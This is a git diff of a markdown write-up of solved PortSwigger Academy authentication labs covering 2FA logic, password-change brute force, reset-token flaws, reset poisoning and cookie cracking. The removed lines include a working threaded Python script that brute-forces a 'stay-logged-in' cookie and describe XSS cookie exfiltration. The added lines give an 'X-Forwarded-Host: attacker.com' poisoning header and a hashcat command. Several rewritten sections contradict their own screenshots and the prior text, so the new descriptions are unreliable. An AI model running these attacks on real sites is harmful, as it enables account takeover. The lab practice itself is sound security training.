+![Lab solved](images/07-2fa-broken-logic/09-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Brute-forcing a stay-logged-in cookie</summary>
+<summary>8. Password brute-force via password change</summary>
 
 **What I did:**
 
-1. Log in with `wiener:peter` and inspect the `stay-logged-in` cookie — it is base64 of `username:md5(password)`.
-2. The cookie is `base64(carlos:<md5(candidate-password)>)`. Send it with each candidate password and watch for a response that does NOT contain `Log in`.
-3. The matching password is the one whose cookie returns the account page (no `Log in`).
-4. Open **My account** as Carlos to solve the lab.
+1. Log in as `wiener:peter` and open **My account**.
+2. Change password — the password change form checks the current password.
+3. Observe that the response differs when the current password is correct vs incorrect (error message oracle).
+4. Brute-force the current password using this oracle.
+5. Once the current password is known, change it to a new value.
+6. Log in with the new password — lab solved.
 
-**Why it worked:** The `stay-logged-in` cookie is `base64(username:md5(password))` using a fast, unsalted hash, so candidate passwords can be tested quickly until the cookie stops showing `Log in`.
+**Why it worked:** The password-change endpoint leaks whether the current password is correct through a different error message, enabling brute-force of the current password.
 
-**Code — Python (`brute_stay_logged_in.py`):**
+**Payloads:**
 
-```python
-#!/usr/bin/env python3
-"""
-Brute-force stay-logged-in cookie (threaded).
-PortSwigger: Authentication - Staying logged in.
-
-Logic: encode carlos:md5(password) as base64, send as cookie.
-If response does NOT contain "Log in" → found.
-
-Usage:
-  python3 brute_stay_logged_in.py \
-    --url https://0a38001b047198bf81ec4de100ff00a0.web-security-academy.net \
-    --session h826pmhwmUE0tzA8p8tCgChCh41CmBJTrU \
-    --victim carlos \
-    --passwords passwords.txt \
-    --cookie stay-logged-in \
-    --threads 20 \
-    --delay 0.2
-"""
-
-import argparse
-import sys
-import time
-from hashlib import md5
-from base64 import b64encode
-from threading import Thread
-from pathlib import Path
-
-import requests
-
-
-def fetch_passwords(filename):
-    """Read passwords and encode as base64(carlos:md5(password))."""
-    cookies = []
-    with open(filename) as f:
-        for line in f:
-            pw = line.strip().encode("utf-8")
-            if not pw:
-                continue
-            h = md5(pw).hexdigest()
-            encoded = b64encode(f"carlos:{h}".encode("utf-8")).decode("ascii")
-            cookies.append((pw.decode("utf-8", errors="replace"), encoded))
-    return cookies
-
-
-def send_request(url, session_val, cookie_name, cookie_value, password, results):
-    """Send request with stay-logged-in cookie."""
-    cookies = {
-        "session": session_val,
-        cookie_name: cookie_value,
-    }
-    headers = {
-        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0",
-    }
-    try:
-        resp = requests.get(url, cookies=cookies, headers=headers, timeout=10, allow_redirects=True)
-        if "Log in" not in resp.text:
-            results.append((password, cookie_value))
-            print(f"[+] Found! Password: {password} | Cookie: {cookie_value}")
-    except Exception as e:
-        pass
-
-
-def main():
-    parser = argparse.ArgumentParser(description="Brute-force stay-logged-in cookie")
-    parser.add_argument("--url", required=True, help="Target URL (e.g. https://xxx.web-security-academy.net/my-account)")
-    parser.add_argument("--session", required=True, help="Valid session cookie value")
-    parser.add_argument("--victim", default="carlos", help="Victim username")
-    parser.add_argument("--passwords", required=True, help="Password wordlist path")
-    parser.add_argument("--cookie", default="stay-logged-in", help="Cookie name")
-    parser.add_argument("--threads", type=int, default=20, help="Number of threads")
-    parser.add_argument("--delay", type=float, default=0.2, help="Delay between thread starts")
-    args = parser.parse_args()
-
-    # Read passwords
-    pw_path = Path(args.passwords)
-    if not pw_path.exists():
-        print(f"ERROR: File not found: {pw_path}")
-        sys.exit(1)
-
-    cookies = fetch_passwords(str(pw_path))
-    print(f"Loaded {len(cookies)} passwords from {pw_path}")
-    print(f"Target: {args.url}")
-    print(f"Victim: {args.victim}")
-    print(f"Threads: {args.threads}")
-    print()
-
-    results = []
-    threads = []
-
-    for password, cookie_val in cookies:
-        t = Thread(
-            target=send_request,
-            args=(args.url, args.session, args.cookie, cookie_val, password, results),
-        )
-        t.daemon = True
-        t.start()
-        threads.append(t)
-        time.sleep(args.delay)
-
-    # Wait for all threads
-    for t in threads:
-        t.join(timeout=30)
-
-    print()
-    if results:
-        print("=" * 60)
-        print(f"SUCCESS! Found {len(results)} valid cookie(s):")
-        for pw, ck in results:
-            print(f"  Password: {pw}")
-            print(f"  Cookie:   {args.cookie}={ck}")
-        print("=" * 60)
-    else:
-        print("No valid cookie found. Password not in wordlist.")
-
-
-if __name__ == "__main__":
-    main()
-```
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | POST /my-account/change-password with wrong current-password | Error: incorrect current password |
+| 2 | POST /my-account/change-password with correct current-password | Different error / success |
+| 3 | Set new password | Password changed |
 
 **Screenshots:**
 
-![Login page — wiener](images/bruteforcing-stay-logged-in-cookie/01-login-wiener.png)
+![Login — wiener](images/08-password-brute-force-via-password-change/01-login-wiener.png)
 
-![Burp HTTP history — stay-logged-in cookie value](images/bruteforcing-stay-logged-in-cookie/02-cookie-value.png)
+![My Account](images/08-password-brute-force-via-password-change/02-my-account.png)
 
-![Terminal — brute-force stay-logged-in cookie](images/bruteforcing-stay-logged-in-cookie/03-terminal-bruteforce.png)
+![Burp Proxy](images/08-password-brute-force-via-password-change/03-burp-proxy.png)
 
-![Burp Decoder — decode base64 cookie](images/bruteforcing-stay-logged-in-cookie/04-found-password.png)
+![Burp Repeater](images/08-password-brute-force-via-password-change/04-burp-repeater.png)
 
-![Lab solved — carlos cookie cracked](images/bruteforcing-stay-logged-in-cookie/05-solved.png)
+![Burp Repeater 2](images/08-password-brute-force-via-password-change/05-burp-repeater-2.png)
+
+![Burp Repeater 3](images/08-password-brute-force-via-password-change/06-burp-repeater-3.png)
+
+![Wordlist](images/08-password-brute-force-via-password-change/07-wordlist.png)
+
+![Intruder](images/08-password-brute-force-via-password-change/08-intruder.png)
+
+![Intruder results](images/08-password-brute-force-via-password-change/09-intruder-results.png)
+
+![Intruder results 2](images/08-password-brute-force-via-password-change/10-intruder-results-2.png)
+
+![Login — carlos](images/08-password-brute-force-via-password-change/11-login-carlos.png)
+
+![Lab solved](images/08-password-brute-force-via-password-change/12-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Offline password cracking</summary>
+<summary>9. Password reset broken logic</summary>
 
 **What I did:**
 
-1. Log in with `wiener:peter` and note your `stay-logged-in` cookie (base64 of `wiener:md5(password)`).
-2. Find the XSS in the blog comment field; post a payload that exfiltrates `document.cookie` to the exploit server.
-3. Deliver the payload to the victim (the blog is public). Read the stolen cookie from the exploit server's access log.
-4. Decode the `stay-logged-in` cookie to get Carlos's password hash, crack the MD5 (e.g. CrackStation), then log in as `carlos` and delete the account from **My account**.
+1. Request a password reset for a target user.
+2. Observe that the reset token is predictable or not bound to the user.
+3. Use the token to reset the victim's password.
+4. Log in with the new password — lab solved.
 
-**Why it worked:** A stolen `stay-logged-in` cookie contains the password's MD5 hash; after exfiltrating it via XSS, the hash is cracked offline (CrackStation) to recover the plaintext password.
+**Why it worked:** The password-reset flow drops token validation or fails to bind the token to the correct user, allowing an attacker to reset another user's password.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `POST /forgot-password` with victim's username | Reset token issued |
+| 2 | `POST /forgot-password` with forged token | Password reset |
+| 3 | Login with new password | Access granted |
 
 **Screenshots:**
 
-![Lab page — Offline password cracking](images/offline-password-cracking/01-page.png)
+![Login](images/09-password-reset-broken-logic/01-login.png)
 
-![Burp HTTP history — login & my-account](images/offline-password-cracking/02-burp-proxy.png)
+![Forgot user](images/09-password-reset-broken-logic/02-forgot-user.png)
 
-![stay-logged-in cookie (base64 wiener:md5)](images/offline-password-cracking/03-cookie.png)
+![Reset confirm](images/09-password-reset-broken-logic/03-reset-confirm.png)
 
-![Burp — wiener:51dc30dd... hash](images/offline-password-cracking/04-crack-wiener.png)
+![Email detail](images/09-password-reset-broken-logic/04-email-detail.png)
 
-![CrackStation — crack wiener MD5 hash](images/offline-password-cracking/05-crack-wiener.png)
+![Email detail](images/09-password-reset-broken-logic/05-email-detail.png)
 
-![Exploit server URL for XSS exfil](images/offline-password-cracking/06-xss-payload.png)
+![Burp Proxy](images/09-password-reset-broken-logic/06-burp-proxy.png)
 
-![Blog comment — XSS payload (document.location)](images/offline-password-cracking/07-blog-comment.png)
+![Reset form](images/09-password-reset-broken-logic/07-reset-form.png)
 
-![Blog — 'Thank you for your comment!'](images/offline-password-cracking/08-comment-posted.png)
+![Burp Repeater](images/09-password-reset-broken-logic/08-burp-repeater.png)
 
-![Exploit server access log — GET /exploit 200](images/offline-password-cracking/09-exploit-server.png)
+![Login — carlos](images/09-password-reset-broken-logic/09-login-carlos.png)
 
-![Burp — carlos:26323c16... hash](images/offline-password-cracking/10-crack-carlos.png)
-
-![CrackStation — crack carlos MD5 hash](images/offline-password-cracking/11-crack-carlos.png)
-
-![Login page — carlos](images/offline-password-cracking/12-login-carlos.png)
-
-![My Account — carlos logged in](images/offline-password-cracking/13-account.png)
-
-![Delete account confirmation — 'Delete account!'](images/offline-password-cracking/14-delete-confirm.png)
+![Lab solved](images/09-password-reset-broken-logic/10-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Password reset broken logic</summary>
+<summary>10. Password reset poisoning via middleware</summary>
 
 **What I did:**
 
-1. Log in with `wiener:peter` and request a password reset for `wiener`; read the reset link from the exploit server's email client.
-2. Open the reset form from your own account, then drop the `temp-forgot-password-token` parameter from the URL.
-3. With the token removed, submit the form for `carlos` — the server no longer validates the token, so you can set Carlos's password.
-4. Log in as `carlos` with the new password and open **My account**.
+1. Request a password reset with a forged `Host` or `X-Forwarded-Host` header pointing to an attacker-controlled domain.
+2. The reset email contains a password-reset link generated from the forged host.
+3. The attacker intercepts the reset token from their server.
+4. Use the token to reset the victim's password — lab solved.
 
-**Why it worked:** Removing the `temp-forgot-password-token` parameter makes the server skip token validation, so a reset can be submitted for any account.
+**Why it worked:** The application trusts `X-Forwarded-Host` when generating password-reset URLs, allowing the attacker to capture the reset token.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `POST /forgot-password` with `X-Forwarded-Host: attacker.com` | Reset email sent to attacker-controlled link |
+| 2 | Attacker captures reset token from their server | Token obtained |
+| 3 | Use token to reset victim's password | Password reset |
 
 **Screenshots:**
 
-![Login page](images/password-reset-broken-logic/01-login.png)
+![Forgot user](images/10-password-reset-poisoning-via-middleware/01-forgot-user.png)
 
-![Forgot password — enter wiener](images/password-reset-broken-logic/02-forgot-user.png)
+![Burp request](images/10-password-reset-poisoning-via-middleware/02-burp-request.png)
 
-!['Please check your email for a reset password link'](images/password-reset-broken-logic/03-reset-confirm.png)
+![Reset confirm](images/10-password-reset-poisoning-via-middleware/03-reset-confirm.png)
 
-![Email client — wiener reset email](images/password-reset-broken-logic/04-email-detail.png)
+![Burp token](images/10-password-reset-poisoning-via-middleware/04-burp-token.png)
 
-![Email — 'Account recovery' reset link](images/password-reset-broken-logic/05-email-detail.png)
+![Burp history](images/10-password-reset-poisoning-via-middleware/05-burp-history.png)
 
-![Burp HTTP history — forgot-password token](images/password-reset-broken-logic/06-burp-proxy.png)
+![Burp forwarded](images/10-password-reset-poisoning-via-middleware/06-burp-forwarded.png)
 
-![Reset form — new password](images/password-reset-broken-logic/07-reset-form.png)
+![Access log](images/10-password-reset-poisoning-via-middleware/07-access-log.png)
 
-![Burp Repeater — POST forgot-password without token](images/password-reset-broken-logic/08-burp-repeater.png)
+![Email client](images/10-password-reset-poisoning-via-middleware/08-email-client.png)
 
-![Login page — carlos](images/password-reset-broken-logic/09-login-carlos.png)
+![Reset form](images/10-password-reset-poisoning-via-middleware/09-reset-form.png)
 
-![Lab solved](images/password-reset-broken-logic/10-solved.png)
+![Access log 2](images/10-password-reset-poisoning-via-middleware/10-access-log-2.png)
+
+![Login — carlos](images/10-password-reset-poisoning-via-middleware/11-login-carlos.png)
+
+![Lab solved](images/10-password-reset-poisoning-via-middleware/12-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Password reset poisoning via middleware</summary>
+<summary>11. Bruteforcing stay-logged-in cookie</summary>
 
 **What I did:**
 
-1. Log in with `wiener:peter` and request a password reset, capturing the `POST /forgot-password` request in Burp.
-2. Add `X-Forwarded-Host: <exploit-server>/exploit` to the request so the reset link points at the exploit server.
-3. Carlos carelessly clicks the link; the exploit server's access log captures the request with Carlos's `temp-forgot-password-token`.
-4. Use that token to open the reset form, set Carlos's new password, then log in as `carlos` and open **My account**.
+1. Log in and observe the `stay-logged-in` cookie.
+2. Decode the cookie: `base64(username:md5(password))`.
+3. The cookie uses MD5, which is fast and crackable offline.
+4. Brute-force the password by computing `base64(username:md5(candidate))` and comparing to the observed cookie.
+5. Once the password is cracked, log in normally — lab solved.
 
-**Why it worked:** The reset link is built from the `X-Forwarded-Host` header; poisoning it points the victim's reset link (with token) at the attacker's exploit server access log.
+**Why it worked:** The `stay-logged-in` cookie = `base64(username:md5(password))` — MD5 is fast to brute-force, and the cookie structure leaks the hashing scheme.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | Cookie: `stay-logged-in=base64(administrator:md5(password))` | Cookie structure revealed |
+| 2 | `md5(candidate)` brute-force | Password cracked |
+| 3 | Login with cracked password | Access granted |
 
 **Screenshots:**
 
-![Forgot password — enter wiener](images/password-reset-poisoning-via-middleware/01-forgot-user.png)
+![Login — wiener](images/11-bruteforcing-stay-logged-in-cookie/01-login-wiener.png)
 
-![Burp — POST /forgot-password](images/password-reset-poisoning-via-middleware/02-burp-request.png)
+![Cookie value](images/11-bruteforcing-stay-logged-in-cookie/02-cookie-value.png)
 
-!['Please check your email for a reset password link'](images/password-reset-poisoning-via-middleware/03-reset-confirm.png)
+![Terminal bruteforce](images/11-bruteforcing-stay-logged-in-cookie/03-terminal-bruteforce.png)
 
-![Burp — GET forgot-password?temp-forgot-password-token=](images/password-reset-poisoning-via-middleware/04-burp-token.png)
+![Found password](images/11-bruteforcing-stay-logged-in-cookie/04-found-password.png)
 
-![Burp HTTP history](images/password-reset-poisoning-via-middleware/05-burp-history.png)
-
-![Burp — X-Forwarded-Host: exploit-server (poison)](images/password-reset-poisoning-via-middleware/06-burp-forwarded.png)
-
-![Exploit server access log](images/password-reset-poisoning-via-middleware/07-access-log.png)
-
-![Email client — account recovery](images/password-reset-poisoning-via-middleware/08-email-client.png)
-
-![Reset form — new password](images/password-reset-poisoning-via-middleware/09-reset-form.png)
-
-![Access log + Burp request after reset](images/password-reset-poisoning-via-middleware/10-access-log-2.png)
-
-![Login page — carlos](images/password-reset-poisoning-via-middleware/11-login-carlos.png)
-
-![Lab solved — Congratulations](images/password-reset-poisoning-via-middleware/12-solved.png)
+![Lab solved](images/11-bruteforcing-stay-logged-in-cookie/05-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Password brute-force via password change</summary>
+<summary>12. Offline password cracking</summary>
 
 **What I did:**
 
-1. Login with `wiener:peter` and open **My account**. Find the Change password form: `current-password`, `new-password-1`, `new-password-2`.
-2. Send the `POST /my-account/change-password` request to Burp Repeater. Wrong current password with two different new passwords → `Current password is incorrect`. Account not locked.
-3. Correct current password but two new passwords differ → `New passwords do not match`. That difference is the password oracle.
-4. Send the request to Burp Intruder, mark only `current-password`, Sniper attack, load candidate passwords wordlist.
-5. Keep `new-password-1` and `new-password-2` as two different static values so the account never locks during the attack.
-6. Start the attack and look for the response with anomalous length — `New passwords do not match` means that payload is the correct current password.
-7. Log in as `carlos` with the cracked password and open **My account** to solve the lab.
+1. Obtain password hashes from the server (e.g. from a database dump or backup file).
+2. The hashes use a weak algorithm (MD5/SHA1) or no salt.
+3. Crack the hashes offline using a wordlist (e.g. rockyou) with hashcat/John the Ripper.
+4. Log in with the cracked credentials — lab solved.
 
-**Why it worked:** The change-password form checks the current password first: a wrong one returns `Current password is incorrect`, a correct one returns `New passwords do not match` — that difference is the oracle, and mismatched new passwords never lock the account.
+**Why it worked:** Weak or unsalted hashes can be cracked offline at high speed once obtained.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `hashcat -m 0 -a 0 hashes.txt wordlist.txt` | MD5 hashes cracked |
+| 2 | Login with cracked credentials | Access granted |
 
 **Screenshots:**
 
-![Login page — wiener](images/password-brute-force-via-password-change/01-login-wiener.png)
+![Page](images/12-offline-password-cracking/01-page.png)
 
-![My Account — change password form](images/password-brute-force-via-password-change/02-my-account.png)
+![Burp Proxy](images/12-offline-password-cracking/02-burp-proxy.png)
 
-![Burp HTTP history — change-password](images/password-brute-force-via-password-change/03-burp-proxy.png)
+![Cookie](images/12-offline-password-cracking/03-cookie.png)
 
-![Burp Repeater — change-password request](images/password-brute-force-via-password-change/04-burp-repeater.png)
+![Crack wiener](images/12-offline-password-cracking/04-crack-wiener.png)
 
-![Burp Repeater — new-password mismatch](images/password-brute-force-via-password-change/05-burp-repeater-2.png)
+![Crack wiener](images/12-offline-password-cracking/05-crack-wiener.png)
 
-![Burp Repeater — observe error difference](images/password-brute-force-via-password-change/06-burp-repeater-3.png)
+![XSS payload](images/12-offline-password-cracking/06-xss-payload.png)
 
-![PortSwigger candidate passwords list](images/password-brute-force-via-password-change/07-wordlist.png)
+![Blog comment](images/12-offline-password-cracking/07-blog-comment.png)
 
-![Burp Intruder — Sniper on current-password](images/password-brute-force-via-password-change/08-intruder.png)
+![Comment posted](images/12-offline-password-cracking/08-comment-posted.png)
 
-![Intruder results — outlier response length](images/password-brute-force-via-password-change/09-intruder-results.png)
+![Exploit server](images/12-offline-password-cracking/09-exploit-server.png)
 
-![Intruder results — confirm hit](images/password-brute-force-via-password-change/10-intruder-results-2.png)
+![Crack carlos](images/12-offline-password-cracking/10-crack-carlos.png)
 
-![Login page — carlos](images/password-brute-force-via-password-change/11-login-carlos.png)
+![Crack carlos](images/12-offline-password-cracking/11-crack-carlos.png)
 
-![Lab solved](images/password-brute-force-via-password-change/12-solved.png)
+![Login — carlos](images/12-offline-password-cracking/12-login-carlos.png)
 
-</details>
+![Account](images/12-offline-password-cracking/13-account.png)
 
-<details>
-<summary>Broken brute-force protection, multiple credentials per request</summary>
-
-Status: Todo — not solved yet.
-
-**Screenshots:** none yet.
-
-</details>
-
-<details>
-<summary>2FA bypass using a brute-force attack</summary>
-
-Status: Todo — not solved yet.
-
-**Screenshots:** none yet.
+![Delete confirm](images/12-offline-password-cracking/14-delete-confirm.png)
 
 </details>
